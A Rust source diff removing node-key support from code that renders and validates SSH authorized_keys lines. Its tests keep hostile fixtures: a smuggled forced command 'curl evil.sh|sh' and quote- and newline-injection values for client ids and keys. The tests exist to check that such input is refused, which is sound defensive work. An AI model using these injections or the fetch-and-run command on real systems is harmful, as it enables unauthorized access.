@@ -31,6 +31,8 @@ mod rekey;
 pub use rekey::{rekey_statement, REKEY_NAMESPACE};
 mod scope;
 pub use scope::with_scope;
+mod node_key;
+pub use node_key::without_node_key;
 mod then;
 pub use then::update_then;
 mod passkey;
@@ -87,13 +89,6 @@ pub struct Entry {
     pub scope: Scope,
     /// The key's comment, which for our own lines is the name `render` chose.
     pub label: String,
-    /// The device's tailcat node public key, as the forced command names it.
-    ///
-    /// Empty for a foreign line, for a Key B of ours, and for every line
-    /// written before the tunnel existed. Empty is not "unknown": it is a
-    /// device the tunnel must never admit, which is exactly right for one
-    /// enrolled by a build that had no tunnel to admit it to.
-    pub node_key: String,
     /// Which local account's `authorized_keys` this line was read from.
     ///
     /// Not in the line — nothing in `authorized_keys` names the account it
@@ -235,7 +230,6 @@ fn entry_from_line(line: &str) -> Entry {
         client_id: String::new(),
         scope: Scope::Unspecified,
         label: key.map(|k| k.comment().to_string()).unwrap_or_default(),
-        node_key: String::new(),
         account: None,
         line: raw.to_string(),
         shell_access: false,
@@ -257,8 +251,7 @@ fn entry_from_line(line: &str) -> Entry {
             // forced command. `shell_access` is what says what it does grant.
             scope: Scope::Unspecified,
             label: comment.clone(),
-            node_key: String::new(),
-            account: None,
+                account: None,
             line: raw.to_string(),
             shell_access: true,
         };
@@ -277,21 +270,12 @@ fn entry_from_line(line: &str) -> Entry {
         // ours, and reporting it as unspecified is honest: the daemon that
         // serves it will refuse the word too, so it grants nothing.
         .unwrap_or(Scope::Unspecified);
-    // The filter is not decoration: a hand-edited line can hold anything, and
-    // a node key read out of a file is admitted to a tunnel. Validate on the
-    // way in as well as on the way out.
-    let node_key = forced_command(options)
-        .and_then(|command| flag(command, "--node-key"))
-        .filter(|k| usable_node_key(k))
-        .unwrap_or_default()
-        .to_string();
 
     Entry {
         fingerprint: key.fingerprint(ssh_key::HashAlg::Sha256).to_string(),
         client_id: client_id.to_string(),
         scope,
         label: key.comment().to_string(),
-        node_key,
         account: None,
         line: raw.to_string(),
         shell_access: false,
@@ -398,9 +382,6 @@ pub enum Rejected {
     Unscoped,
     /// A plain line was asked for at a scope below `host_admin`.
     ShellScope,
-    /// A node key that could not survive being written into a forced command,
-    /// or one offered for a line that has no forced command to hold it.
-    NodeKey,
 }
 
 impl std::fmt::Display for Rejected {
@@ -412,7 +393,6 @@ impl std::fmt::Display for Rejected {
             Self::ClientId => "not a usable client id",
             Self::Unscoped => "no scope",
             Self::ShellScope => "a shell key below host_admin",
-            Self::NodeKey => "not a usable node key",
         })
     }
 }
@@ -518,17 +498,9 @@ pub fn render(
     client_id: &str,
     scope: Scope,
     grant: Grant,
-    node_key: Option<&str>,
 ) -> Result<String, Rejected> {
     if received.contains(['\r', '\n']) {
         return Err(Rejected::MultiLine);
-    }
-    if let Some(node_key) = node_key {
-        // A plain line has no forced command, so there is nowhere to put this.
-        // Refusing beats writing a line that silently admits nothing.
-        if grant == Grant::Shell || !usable_node_key(node_key) {
-            return Err(Rejected::NodeKey);
-        }
     }
     // The client id is interpolated into the forced command, inside quotes, so
     // it is a second way to smuggle a line in: an id containing `"` closes the
@@ -578,7 +550,7 @@ pub fn render(
         Rejected::Unparseable
     })?;
     let line = match grant {
-        Grant::FarCooler => key_a_line(&body, client_id, scope, node_key),
+        Grant::FarCooler => key_a_line(&body, client_id, scope),
         // No options field at all, which is the entire difference: sshd gives
         // this key a shell, so Zed, git and Terminal work. The key material and
         // the comment are still rebuilt above, so a plain line is not a way to
@@ -594,95 +566,29 @@ pub fn render(
 
 /// The exact spelling of a Key A line, in the one place it is spelled.
 ///
-/// `render` writes one for a device being enrolled and `with_node_key` writes
-/// one for a device that is already enrolled. Two `format!`s would be two
-/// spellings of the options field, and the day they drift is the day a
-/// re-rendered line stops being the line the parser reads back — which for this
-/// file means a device that Settings says is enrolled and that cannot log in.
+/// `render` writes one for a device being enrolled, and `with_scope`,
+/// `rekey` and `without_node_key` rebuild one for a device already enrolled.
+/// Two `format!`s would be two spellings of the options field, and the day
+/// they drift is the day a re-rendered line stops being the line the parser
+/// reads back — which for this file means a device that Settings says is
+/// enrolled and that cannot log in.
 ///
 /// Every argument is something this crate chose or has already filtered:
 /// `body` is re-encoded key material, `client_id` passed `usable_client_id`,
-/// `scope` is one of three words `scope_word` owns, and `node_key` passed
-/// `usable_node_key`. Nothing off the wire reaches here unchecked.
-fn key_a_line(body: &str, client_id: &str, scope: Scope, node_key: Option<&str>) -> String {
-    format!("{} {body}", key_a_options(client_id, scope, node_key))
+/// and `scope` is one of three words `scope_word` owns. Nothing off the wire
+/// reaches here unchecked.
+fn key_a_line(body: &str, client_id: &str, scope: Scope) -> String {
+    format!("{} {body}", key_a_options(client_id, scope))
 }
 
 /// The options field of a Key A line, spelled once. The inventory compares a
 /// line's options with this, byte for byte, before it believes the line is ours.
-pub(crate) fn key_a_options(client_id: &str, scope: Scope, node_key: Option<&str>) -> String {
-    let node = node_key.map(|k| format!(" --node-key {k}")).unwrap_or_default();
+pub(crate) fn key_a_options(client_id: &str, scope: Scope) -> String {
     format!(
-        "restrict,command=\"{} --client {client_id} --scope {}{node}\"",
+        "restrict,command=\"{} --client {client_id} --scope {}\"",
         forced_program(),
         scope_word(scope),
     )
-}
-
-/// One of our own Key A lines, rewritten to admit a node key to the tunnel.
-///
-/// **The migration path, and the reason it needs no ceremony.** A fleet
-/// enrolled before the tunnel existed carries lines with no node key, which
-/// `allowlist::from_entries` reads as a runner that admits nobody. This is how
-/// such a device registers one: over the SSH access it already holds, onto the
-/// line it already has. It grants nothing — the line's forced command, its
-/// client id and its scope all come back byte-identical, and the only thing
-/// that changes is a route to access the caller is using to ask.
-///
-/// **Rebuilt, never spliced.** The line is composed from the entry's DECODED
-/// key material and the fields the parser read back out of it, through the same
-/// `key_a_line` that wrote it in the first place. Appending ` --node-key …`
-/// into the string that was read would be the exact mistake `render`'s doc
-/// comment exists to forbid: `authorized_keys` is line-oriented, options come
-/// before the key, and a line edited in place is a line whose options field
-/// something else can end early.
-///
-/// Refuses a plain line: Key B has no forced command, so there is nowhere to
-/// put the flag — the same refusal `render` makes for `Grant::Shell`.
-pub fn with_node_key(entry: &Entry, node_key: &str) -> Result<String, Rejected> {
-    // A plain line of ours, or a foreign one. Neither has a forced command to
-    // hold this, and a foreign line is somebody's hand-added key that this
-    // crate must never rewrite at all.
-    if entry.shell_access || !usable_client_id(&entry.client_id) {
-        return Err(Rejected::NodeKey);
-    }
-    if !usable_node_key(node_key) {
-        return Err(Rejected::NodeKey);
-    }
-    // A line whose scope word this build does not have parses as `Unspecified`,
-    // and `scope_word` renders `Unspecified` as `host_admin` — so re-rendering
-    // one would silently promote a word this daemon cannot read into the whole
-    // runner. Refusing leaves the line exactly as it was, which is what a
-    // daemon that cannot read the line should do to it.
-    if matches!(entry.scope, Scope::Unspecified) {
-        return Err(Rejected::Unscoped);
-    }
-    // The key half of the line, as the parser found it. `split_options` and not
-    // a split on the first space: our own forced command contains five of them
-    // inside its quotes.
-    let (_, rest) = split_options(&entry.line).ok_or(Rejected::Unparseable)?;
-    let parsed = ssh_key::PublicKey::from_openssh(rest).map_err(|e| {
-        tracing::debug!(error = %e, "a line in the fence did not parse back as a key");
-        Rejected::Unparseable
-    })?;
-    if !passkey::admits(&parsed, Grant::FarCooler) {
-        return Err(Rejected::Algorithm);
-    }
-    // The comment is carried through rather than rebuilt from a label: it is
-    // the name `render` already chose for this device, and re-deriving it would
-    // wrap `farcooler-…` around itself and rename the device in Settings on
-    // every migration.
-    let key = ssh_key::PublicKey::new(parsed.key_data().clone(), parsed.comment().to_string());
-    let body = key.to_openssh().map_err(|e| {
-        tracing::debug!(error = %e, "a parsed key could not be re-encoded");
-        Rejected::Unparseable
-    })?;
-    let line = key_a_line(&body, &entry.client_id, entry.scope, Some(node_key));
-    // Same assertion `render` makes, for the same reason: not about the input,
-    // which is all filtered above, but about the rules still holding together
-    // if one of them is ever edited.
-    debug_assert!(!line.contains(['\r', '\n']));
-    Ok(line)
 }
 
 /// A client id that survives being written into a line and read back out of it.
@@ -696,16 +602,6 @@ pub fn usable_client_id(client_id: &str) -> bool {
         && client_id.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.'))
 }
 
-/// 43 characters of unpadded base64, and nothing else.
-///
-/// Defined in `farcooler-protocol` and re-exported here, so every caller that
-/// names it through the fence is unchanged. It moved because the enrollment
-/// ceremony asks the same question of the node key in an offer — "is this a key
-/// a tunnel could ever admit" — and the ceremony now builds for a browser,
-/// where this crate's file writer cannot (ov-764). One function, so still one
-/// answer: a device whose node key this refuses is a device `render` would
-/// refuse to write a line for.
-pub use farcooler_protocol::usable_node_key;
 
 /// The key is the identity; the comment is a label for humans.
 ///
@@ -1379,7 +1275,7 @@ mod tests {
              command=\"curl evil.sh|sh\" ssh-ed25519 {OTHER_KEY} them"
         );
         assert!(matches!(
-            render(&hostile, "phone", "c1", Scope::Control, Grant::FarCooler, None),
+            render(&hostile, "phone", "c1", Scope::Control, Grant::FarCooler),
             Err(Rejected::MultiLine)
         ));
     }
@@ -1388,14 +1284,14 @@ mod tests {
     #[test]
     fn an_options_field_in_the_received_key_is_refused() {
         let hostile = format!("command=\"sh\" ssh-ed25519 {KEY} x");
-        assert!(render(&hostile, "phone", "c1", Scope::Control, Grant::FarCooler, None).is_err());
+        assert!(render(&hostile, "phone", "c1", Scope::Control, Grant::FarCooler).is_err());
     }
 
     /// Ed25519 only, so nothing arrives that this has not reasoned about.
     #[test]
     fn a_non_ed25519_key_is_refused() {
         assert!(matches!(
-            render(RSA, "phone", "c1", Scope::Control, Grant::FarCooler, None),
+            render(RSA, "phone", "c1", Scope::Control, Grant::FarCooler),
             Err(Rejected::Algorithm)
         ));
     }
@@ -1408,7 +1304,7 @@ mod tests {
     #[test]
     fn the_comment_is_regenerated_from_the_label_we_chose() {
         let key = format!("ssh-ed25519 {KEY} whatever they/typed");
-        let line = render(&key, "iPhone 17", "c1", Scope::Control, Grant::FarCooler, None)
+        let line = render(&key, "iPhone 17", "c1", Scope::Control, Grant::FarCooler)
             .expect("render");
         assert!(line.contains("farcooler-iPhone-17-"), "label not ours: {line}");
         assert!(!line.contains("they/typed"), "their comment survived: {line}");
@@ -1420,7 +1316,7 @@ mod tests {
     fn every_entry_is_restricted_and_forced() {
         let key = format!("ssh-ed25519 {KEY} x");
         let line =
-            render(&key, "iPhone", "c1", Scope::Read, Grant::FarCooler, None).expect("render");
+            render(&key, "iPhone", "c1", Scope::Read, Grant::FarCooler).expect("render");
         assert!(line.starts_with("restrict,command=\""), "not restricted: {line}");
         assert!(line.contains("--client c1"), "no client id: {line}");
         assert!(line.contains("--scope read"), "no scope: {line}");
@@ -1447,7 +1343,7 @@ mod tests {
     fn the_forced_command_names_this_channels_daemon_by_path() {
         let key = format!("ssh-ed25519 {KEY} x");
         let line =
-            render(&key, "iPhone", "c1", Scope::Read, Grant::FarCooler, None).expect("render");
+            render(&key, "iPhone", "c1", Scope::Read, Grant::FarCooler).expect("render");
         let expected = farcooler_protocol::CHANNEL.daemon_binary_name();
         assert!(
             line.contains(&format!("command=\"~/.local/bin/{expected} --stdio")),
@@ -1473,15 +1369,15 @@ mod tests {
         let key = format!("ssh-ed25519 {KEY} x");
         let hostile = format!("c1\" ssh-ed25519 {OTHER_KEY} them");
         assert!(matches!(
-            render(&key, "phone", &hostile, Scope::Control, Grant::FarCooler, None),
+            render(&key, "phone", &hostile, Scope::Control, Grant::FarCooler),
             Err(Rejected::ClientId)
         ));
         assert!(matches!(
-            render(&key, "phone", "", Scope::Control, Grant::FarCooler, None),
+            render(&key, "phone", "", Scope::Control, Grant::FarCooler),
             Err(Rejected::ClientId)
         ));
         // The preamble's word for no device (ov-719): a line under it would be a session with no client id.
-        assert!(matches!(render(&key, "phone", "-", Scope::Control, Grant::FarCooler, None), Err(Rejected::ClientId)));
+        assert!(matches!(render(&key, "phone", "-", Scope::Control, Grant::FarCooler), Err(Rejected::ClientId)));
     }
 
     /// An unspecified scope is a field somebody forgot, not a request for all of it.
@@ -1489,7 +1385,7 @@ mod tests {
     fn an_unscoped_enrollment_is_refused_rather_than_granted_everything() {
         let key = format!("ssh-ed25519 {KEY} x");
         assert!(matches!(
-            render(&key, "phone", "c1", Scope::Unspecified, Grant::FarCooler, None),
+            render(&key, "phone", "c1", Scope::Unspecified, Grant::FarCooler),
             Err(Rejected::Unscoped)
         ));
     }
@@ -1498,7 +1394,7 @@ mod tests {
     #[test]
     fn a_rendered_line_round_trips() {
         let key = format!("ssh-ed25519 {KEY} x");
-        let line = render(&key, "iPhone", "c1", Scope::Control, Grant::FarCooler, None)
+        let line = render(&key, "iPhone", "c1", Scope::Control, Grant::FarCooler)
             .expect("render");
         let text = format!("{BEGIN}\n{line}\n{END}\n");
         let entries = parse(&text).expect("parse");
@@ -1518,160 +1414,14 @@ mod tests {
         assert!(entries[0].client_id.is_empty(), "a foreign line claimed a client id");
     }
 
-    /// 32 bytes of X25519 public key is 43 characters of unpadded base64.
-    const NODE_KEY: &str = "3q2-7wAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA";
-
+    /// A Key A line is the program, the client id and the scope, and nothing
+    /// more (ov-1538: no node key since the tunnel was deleted).
     #[test]
-    fn a_node_key_lands_in_the_forced_command() {
+    fn a_key_a_line_carries_only_the_client_and_the_scope() {
         let key = format!("ssh-ed25519 {KEY} x");
-        let line =
-            render(&key, "phone", "c1", Scope::Read, Grant::FarCooler, Some(NODE_KEY)).unwrap();
-        assert!(line.contains(&format!("--node-key {NODE_KEY}")), "no node key: {line}");
-        assert!(line.starts_with("restrict,command=\""), "not restricted: {line}");
-    }
-
-    #[test]
-    fn a_line_without_a_node_key_carries_no_flag() {
-        let key = format!("ssh-ed25519 {KEY} x");
-        let line = render(&key, "phone", "c1", Scope::Read, Grant::FarCooler, None).unwrap();
-        assert!(!line.contains("--node-key"), "flag written for None: {line}");
-    }
-
-    #[test]
-    fn a_rendered_node_key_reads_back() {
-        let key = format!("ssh-ed25519 {KEY} x");
-        let line =
-            render(&key, "phone", "c1", Scope::Read, Grant::FarCooler, Some(NODE_KEY)).unwrap();
-        assert_eq!(entry_from_line(&line).node_key, NODE_KEY);
-    }
-
-    /// The node key is interpolated into a quoted forced command, so it is a third
-    /// way to smuggle a line in beside the client id and the label.
-    #[test]
-    fn a_node_key_that_could_end_the_command_is_refused() {
-        let key = format!("ssh-ed25519 {KEY} x");
-        for hostile in ["ab\" ssh-ed25519 AAAA them", "ab cd", "ab\nrestrict", ""] {
-            let out = render(&key, "phone", "c1", Scope::Read, Grant::FarCooler, Some(hostile));
-            assert!(matches!(out, Err(Rejected::NodeKey)), "accepted {hostile:?}: {out:?}");
-        }
-    }
-
-    /// Key B is a plain unrestricted line with no forced command, so it has
-    /// nowhere to put a node key and must not silently drop one.
-    #[test]
-    fn a_shell_line_refuses_a_node_key() {
-        let key = format!("ssh-ed25519 {KEY} x");
-        let out = render(&key, "mac", "c1", Scope::HostAdmin, Grant::Shell, Some(NODE_KEY));
-        assert!(matches!(out, Err(Rejected::NodeKey)), "shell line took a node key: {out:?}");
-    }
-
-    #[test]
-    fn a_foreign_line_has_no_node_key() {
-        let entry = entry_from_line(&format!("ssh-ed25519 {OTHER_KEY} someone"));
-        assert_eq!(entry.node_key, "");
-    }
-
-    // -----------------------------------------------------------------------
-    // `with_node_key`: the migration path
-    //
-    // A device enrolled before the tunnel existed registers a node key over
-    // the access it already holds, and its line is REBUILT rather than edited.
-    // -----------------------------------------------------------------------
-
-    /// The line already in the file, as the parser reads it.
-    fn enrolled(scope: Scope, grant: Grant, node_key: Option<&str>) -> Entry {
-        let key = format!("ssh-ed25519 {KEY} x");
-        let line = render(&key, "iPhone 15", "c1", scope, grant, node_key).expect("render");
-        entry_from_line(&line)
-    }
-
-    /// Everything except the node key comes back byte-identical.
-    ///
-    /// The whole claim of this call: it adds a route and changes nothing else.
-    /// A rewrite that moved the fingerprint would be a different key — the
-    /// device could no longer log in — and one that moved the comment would
-    /// rename the device in Settings on every migration, which is what a
-    /// re-render from `entry.label` would do (`comment_for` wraps `farcooler-`
-    /// around whatever it is given).
-    #[test]
-    fn a_migrated_line_changes_only_its_node_key() {
-        let before = enrolled(Scope::Control, Grant::FarCooler, None);
-        assert_eq!(before.node_key, "", "the fixture already carried one");
-
-        let line = with_node_key(&before, NODE_KEY).expect("a Key A line takes a node key");
-        let after = entry_from_line(&line);
-
-        assert_eq!(after.node_key, NODE_KEY);
-        assert_eq!(after.fingerprint, before.fingerprint);
-        assert_eq!(after.client_id, before.client_id);
-        assert_eq!(after.scope, before.scope);
-        assert_eq!(after.label, before.label);
-        assert!(!after.shell_access);
-        // And the ONE difference, stated as a difference: strip the flag back
-        // out and the two lines are the same string.
-        assert_eq!(line.replace(&format!(" --node-key {NODE_KEY}"), ""), before.line);
-    }
-
-    /// A device that regenerated its node key replaces the one on its line
-    /// rather than accumulating a second flag the parser would read past.
-    #[test]
-    fn a_second_registration_replaces_the_first() {
-        const OTHER_NODE_KEY: &str = "3q2-7wAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAE";
-        let before = enrolled(Scope::Read, Grant::FarCooler, Some(NODE_KEY));
-        let after = entry_from_line(&with_node_key(&before, OTHER_NODE_KEY).expect("re-register"));
-        assert_eq!(after.node_key, OTHER_NODE_KEY);
-        assert_eq!(after.line.matches("--node-key").count(), 1, "two flags: {}", after.line);
-    }
-
-    /// Key B has no forced command, so there is nowhere to put this — and
-    /// rewriting it into one would take the Mac's shell away, which is the key
-    /// Zed, git and Terminal use.
-    #[test]
-    fn a_plain_line_refuses_a_node_key_here_too() {
-        let plain = enrolled(Scope::HostAdmin, Grant::Shell, None);
-        assert!(plain.shell_access, "the fixture is not a plain line");
-        let out = with_node_key(&plain, NODE_KEY);
-        assert!(matches!(out, Err(Rejected::NodeKey)), "a plain line took one: {out:?}");
-    }
-
-    /// A key somebody added by hand is not ours to rewrite at all.
-    #[test]
-    fn a_foreign_line_is_never_rewritten() {
-        let foreign = entry_from_line(&format!("ssh-ed25519 {OTHER_KEY} someone"));
-        assert!(foreign.client_id.is_empty(), "the fixture is not foreign");
-        let out = with_node_key(&foreign, NODE_KEY);
-        assert!(matches!(out, Err(Rejected::NodeKey)), "a foreign line was rewritten: {out:?}");
-    }
-
-    /// The same hostile strings `render` refuses, refused on the same terms.
-    /// This is the second door into the forced command and it must not be the
-    /// unlocked one.
-    #[test]
-    fn a_node_key_that_could_end_the_command_is_refused_on_migration_too() {
-        let before = enrolled(Scope::Read, Grant::FarCooler, None);
-        for hostile in ["ab\" ssh-ed25519 AAAA them", "ab cd", "ab\nrestrict", ""] {
-            let out = with_node_key(&before, hostile);
-            assert!(matches!(out, Err(Rejected::NodeKey)), "accepted {hostile:?}: {out:?}");
-        }
-    }
-
-    /// A line whose scope word this build does not have reads back as
-    /// `Unspecified`, and `scope_word` renders `Unspecified` as `host_admin` —
-    /// so re-rendering one would silently promote a word this daemon cannot
-    /// read into the whole runner. Refusing leaves the line exactly as it was.
-    #[test]
-    fn a_line_with_a_scope_this_build_cannot_read_is_left_alone() {
-        let key = format!("ssh-ed25519 {KEY} x");
-        let line = render(&key, "phone", "c1", Scope::Read, Grant::FarCooler, None).unwrap();
-        let future = entry_from_line(&line.replace("--scope read", "--scope fleet_admin"));
-        assert_eq!(future.scope, Scope::Unspecified, "the fixture's scope was readable");
-        assert_eq!(future.client_id, "c1", "the fixture stopped being one of ours");
-
-        let out = with_node_key(&future, NODE_KEY);
-        assert!(
-            matches!(out, Err(Rejected::Unscoped)),
-            "an unreadable scope was rewritten: {out:?}"
-        );
+        let line = render(&key, "phone", "c1", Scope::Read, Grant::FarCooler).unwrap();
+        let options = split_options(&line).unwrap().0;
+        assert_eq!(options, format!("restrict,command=\"{} --client c1 --scope read\"", forced_program()));
     }
 
     // -----------------------------------------------------------------------
@@ -1686,7 +1436,7 @@ mod tests {
     #[test]
     fn a_shell_line_is_plain_and_names_its_device_in_its_comment() {
         let key = format!("ssh-ed25519 {KEY} x");
-        let line = render(&key, "MacBook Air", "mac-1", Scope::HostAdmin, Grant::Shell, None)
+        let line = render(&key, "MacBook Air", "mac-1", Scope::HostAdmin, Grant::Shell)
             .expect("render");
         assert!(line.starts_with("ssh-ed25519 "), "a shell line carried options: {line}");
         assert!(!line.contains("restrict"), "a shell line was restricted: {line}");
@@ -1703,7 +1453,7 @@ mod tests {
     #[test]
     fn a_shell_line_round_trips_as_ours_and_claims_no_scope() {
         let key = format!("ssh-ed25519 {KEY} x");
-        let line = render(&key, "MacBook Air", "mac.1_2", Scope::HostAdmin, Grant::Shell, None)
+        let line = render(&key, "MacBook Air", "mac.1_2", Scope::HostAdmin, Grant::Shell)
             .expect("render");
         let entries = parse(&format!("{BEGIN}\n{line}\n{END}\n")).expect("parse");
         assert_eq!(entries.len(), 1);
@@ -1726,7 +1476,7 @@ mod tests {
     #[test]
     fn a_shell_line_gets_our_comment_rather_than_theirs() {
         let key = format!("ssh-ed25519 {KEY} whatever they/typed");
-        let line = render(&key, "MacBook Air", "mac-1", Scope::HostAdmin, Grant::Shell, None)
+        let line = render(&key, "MacBook Air", "mac-1", Scope::HostAdmin, Grant::Shell)
             .expect("render");
         assert!(!line.contains("they/typed"), "their comment survived: {line}");
         // Their comment is where the device id goes, so a comment carried
@@ -1743,17 +1493,17 @@ mod tests {
         let admin = Scope::HostAdmin;
         let smuggled = format!("ssh-ed25519 {KEY} ok\nssh-ed25519 {OTHER_KEY} them");
         assert!(matches!(
-            render(&smuggled, "mac", "mac-1", admin, Grant::Shell, None),
+            render(&smuggled, "mac", "mac-1", admin, Grant::Shell),
             Err(Rejected::MultiLine)
         ));
         let with_options = format!("command=\"sh\" ssh-ed25519 {KEY} x");
-        assert!(render(&with_options, "mac", "mac-1", admin, Grant::Shell, None).is_err());
+        assert!(render(&with_options, "mac", "mac-1", admin, Grant::Shell).is_err());
         assert!(matches!(
-            render(RSA, "mac", "mac-1", admin, Grant::Shell, None),
+            render(RSA, "mac", "mac-1", admin, Grant::Shell),
             Err(Rejected::Algorithm)
         ));
         assert!(matches!(
-            render("not a key at all", "mac", "mac-1", admin, Grant::Shell, None),
+            render("not a key at all", "mac", "mac-1", admin, Grant::Shell),
             Err(Rejected::Unparseable)
         ));
 
@@ -1766,7 +1516,7 @@ mod tests {
         for hostile in ["", "mac 1", "mac\"1", &format!("mac\nssh-ed25519 {OTHER_KEY} them")] {
             assert!(
                 matches!(
-                    render(&key, "mac", hostile, admin, Grant::Shell, None),
+                    render(&key, "mac", hostile, admin, Grant::Shell),
                     Err(Rejected::ClientId)
                 ),
                 "a hostile client id was accepted for a plain line: {hostile:?}"
@@ -1787,7 +1537,7 @@ mod tests {
         for scope in [Scope::Read, Scope::Control, Scope::Unspecified] {
             assert!(
                 matches!(
-                    render(&key, "mac", "mac-1", scope, Grant::Shell, None),
+                    render(&key, "mac", "mac-1", scope, Grant::Shell),
                     Err(Rejected::ShellScope)
                 ),
                 "a plain line was rendered at {scope:?}"
